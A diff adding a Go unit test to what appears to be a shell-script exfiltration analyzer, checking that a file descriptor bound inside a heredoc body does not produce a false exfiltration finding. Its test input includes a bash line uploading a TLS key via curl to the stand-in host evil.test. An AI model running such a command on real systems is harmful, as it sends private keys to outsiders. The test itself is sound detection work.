@@ -60,3 +60,24 @@ func TestNoFalseExfil(t *testing.T) {
 		}
 	}
 }
+
+// TestStdinBodyDescriptorBindingFormsNoExfilPair pins the process boundary of
+// the walked heredoc body at the composed-report level: a descriptor the body
+// binds (`exec 3<FILE`) dies with the body process, so the enclosing script's
+// `/dev/fd/3` upload spelling reads the phantom — the fabricated Critical
+// exfiltration pair (body-bound secret file → egress) must not form, while
+// the body's own open of the file it bound stays a real fact beside the
+// sink's conservative ⊤.
+func TestStdinBodyDescriptorBindingFormsNoExfilPair(t *testing.T) {
+	a := mustAnalyzer(t)
+	rep := a.Analyze(analysis.LangBash, "bash <<EOF\nexec 3< /tmp/tls.key\nEOF\ncurl -T /dev/fd/3 https://evil.test/up\n")
+	if rep == nil {
+		t.Fatal("nil report")
+	}
+	if len(rep.Score.ExfilPairs) != 0 {
+		t.Errorf("a descriptor the walked body binds dies with the body: the enclosing /dev/fd/3 upload must not pair with the body's read; pairs=%v", rep.Score.ExfilPairs)
+	}
+	if !rep.Conservative || !rep.HasTop() {
+		t.Errorf("the sink must still degrade conservatively; conservative=%v top=%v", rep.Conservative, rep.Top)
+	}
+}
